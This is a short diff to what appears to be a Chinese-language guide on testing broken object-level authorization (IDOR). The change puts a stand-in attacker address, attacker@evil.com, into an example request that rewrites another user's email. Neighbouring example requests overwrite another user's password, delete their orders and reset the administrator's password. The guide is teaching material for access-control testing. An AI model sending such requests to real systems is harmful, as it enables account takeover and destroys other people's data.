@@ -17,7 +17,7 @@ for uid in range(1, 100):
 
 确认读越权后，测试更危险的写操作：
 ```
-PUT /api/users/1002 {"email": "<EMAIL-REDACTED>"}    → 修改他人邮箱
+PUT /api/users/1002 {"email": "attacker@evil.com"}    → 修改他人邮箱
 PATCH /api/users/1002 {"password": "hacked"}           → 修改他人密码
 DELETE /api/orders/5003                                 → 删除他人订单
 POST /api/users/1/reset-password                        → 重置管理员密码
